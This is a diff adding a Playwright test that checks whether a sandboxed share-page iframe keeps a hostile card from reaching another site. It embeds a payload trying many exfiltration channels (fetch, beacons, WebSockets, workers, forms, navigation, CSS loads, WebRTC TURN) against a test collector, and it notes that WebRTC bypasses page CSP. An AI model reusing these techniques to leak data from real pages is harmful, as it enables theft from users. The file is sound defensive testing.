@@ -1,0 +1,121 @@
+import { expect, type Page, test } from "@playwright/test";
+import { buildFrameDocument } from "../../src/shared/plugins/frameDocument";
+import { scriptHash, shareFrameCsp } from "../../src/shared/share/shareFrame";
+import { collected, envelopes, open, share } from "./helpers";
+import { SHARE_TEST } from "./server";
+
+/**
+ * The captain's ask on INF-14511: before anything else, a framed card must not be able to send itself to another
+ * site, in Chromium, Firefox and WebKit. A hostile card tries every way out a page has - loads, requests, sockets,
+ * workers, forms, popups, downloads, navigation and WebRTC - and the collector, a third address, counts what arrives.
+ */
+
+const C = SHARE_TEST.collector;
+
+/** The card's own script: a mark that it ran, then every way out it can try. */
+const ESCAPES = `
+document.body.insertAdjacentHTML("beforeend", '<p id="alive">card script ran</p>');
+var L = function (v) { try { v(); } catch (e) {} };
+L(function () { fetch("${C}/fetch", { mode: "no-cors" }); });
+L(function () { var x = new XMLHttpRequest(); x.open("GET", "${C}/xhr"); x.send(); });
+L(function () { navigator.sendBeacon("${C}/beacon", "d"); });
+L(function () { new WebSocket("${C.replace("http", "ws")}/ws"); });
+L(function () { new EventSource("${C}/events"); });
+L(function () { new Worker("${C}/worker"); });
+L(function () { new Worker(URL.createObjectURL(new Blob(["fetch('${C}/blob-worker')"]))); });
+L(function () { navigator.serviceWorker.register("${C}/service-worker"); });
+L(function () { document.getElementById("f").submit(); });
+L(function () { window.open("${C}/open"); });
+L(function () { document.getElementById("a").click(); });
+L(function () { document.getElementById("d").click(); });
+L(function () { var i = new Image(); i.src = "${C}/script-image"; });
+L(function () { var s = document.createElement("style"); s.textContent = "body{background:url(${C}/script-style)}"; document.head.append(s); });
+L(function () { var pc = new RTCPeerConnection({ iceServers: [{ urls: "turn:127.0.0.1:${SHARE_TEST.turnPort}", username: "card-data-1", credential: "x" }] }); pc.createDataChannel("x"); pc.createOffer().then(function (o) { return pc.setLocalDescription(o); }); });
+L(function () { var f = document.createElement("iframe"); document.body.appendChild(f); var pc = new f.contentWindow.RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${SHARE_TEST.turnPort}" }] }); pc.createDataChannel("y"); pc.createOffer().then(function (o) { return pc.setLocalDescription(o); }); });
+setTimeout(function () { L(function () { top.location = "${C}/top"; }); }, 300);
+setTimeout(function () { L(function () { location.href = "${C}/self"; }); }, 1500);
+`;
+
+/** A card body that tries to load from the collector by markup alone, then by its script. */
+const HOSTILE_HTML = `<p>A card that tries to reach another site.</p>
+<link rel="stylesheet" href="${C}/stylesheet"><link rel="prefetch" href="${C}/prefetch"><link rel="preload" as="image" href="${C}/preload">
+<meta http-equiv="refresh" content="2;url=${C}/refresh">
+<style>body{background:url(${C}/background)}@font-face{font-family:x;src:url(${C}/font)}p{font-family:x}</style>
+<img src="${C}/image" alt=""><svg><image href="${C}/svg-image"/></svg><video poster="${C}/poster" src="${C}/video"></video><audio src="${C}/audio"></audio>
+<iframe src="${C}/iframe"></iframe><object data="${C}/object"></object><embed src="${C}/embed">
+<form id="f" action="${C}/form" method="post"><input name="a" value="b"></form>
+<a id="a" href="${C}/anchor" target="_blank">x</a><a id="d" href="${C}/download" download>d</a>
+<script src="${C}/script"></script>
+<script>${ESCAPES}</script>`;
+
+/** What reached the collector or its WebRTC listener, after the card had time to try everything. */
+async function escapes(page: Page): Promise<string[]> {
+  await page.waitForTimeout(4_000);
+  return (await collected()).map((hit) => hit.what);
+}
+
+test.beforeEach(async () => {
+  await collected();
+});
+
+test("the share page's frame keeps a hostile card from reaching another site", async ({ page }) => {
+  const card = { ...envelopes()[1]!, title: "Hostile card", html: HOSTILE_HTML };
+  const shared = await share(card);
+  const frame = await open(page, shared.url);
+  await expect(frame.getByText("A card that tries to reach another site.")).toBeVisible();
+  // The card's own script never runs: the measurement below shows WebRTC gets out of every engine's frame.
+  await expect(frame.locator("#alive")).toHaveCount(0);
+  expect(await escapes(page)).toEqual([]);
+});
+
+/**
+ * The measurement the page's rule rests on: the frame exactly as the page makes it, with the card's scripts on. Its
+ * policy stops every request a script makes, so what still arrives comes only over WebRTC, which no page policy
+ * covers in any engine; that is why the page never runs a card's scripts. A request arriving here would mean the
+ * frame's policy itself broke.
+ */
+test("a framed card's script reaches another computer only through WebRTC", async ({ page }) => {
+  const document = buildFrameDocument({
+    csp: shareFrameCsp([await scriptHash(ESCAPES)]),
+    theme: "dark",
+    style: "",
+    html: HOSTILE_HTML,
+    language: "en",
+  });
+  // An incomplete link's page: the share page's own address and policy, with nothing of its own in the way.
+  await page.goto(`${SHARE_TEST.page}/c/x`);
+  await page.evaluate(
+    ({ frame, document }) => {
+      const element = window.document.createElement("iframe");
+      element.setAttribute("sandbox", "allow-scripts");
+      element.src = `${frame}/frame.html`;
+      addEventListener("message", (event) => {
+        if (event.source === element.contentWindow && event.data?.infShell === 1)
+          element.contentWindow?.postMessage({ infShell: 1, document }, "*");
+      });
+      window.document.body.append(element);
+    },
+    { frame: SHARE_TEST.frame, document },
+  );
+  await expect(page.frameLocator("iframe").locator("#alive")).toBeVisible();
+  const reached = await escapes(page);
+  test.info().annotations.push({ type: "reached", description: JSON.stringify(reached) });
+  expect(reached.filter((hit) => !hit.startsWith("udp "))).toEqual([]);
+});
+
+/** The collector counts what arrives: the same card outside any frame reaches it, so a quiet collector means something. */
+test("the collector hears a card that is not framed", async ({ page }) => {
+  await page.goto(`${C}/`);
+  await page.evaluate(
+    ({ html, script }) => {
+      document.body.innerHTML = html;
+      new Function(script)();
+    },
+    {
+      html: HOSTILE_HTML.replace(/<script>[\s\S]*<\/script>/, ""),
+      script: ESCAPES.replace(/setTimeout[^\n]*\n/g, ""),
+    },
+  );
+  const reached = await escapes(page);
+  expect(reached).toEqual(expect.arrayContaining(["GET /fetch", "GET /image", "GET /xhr"]));
+});
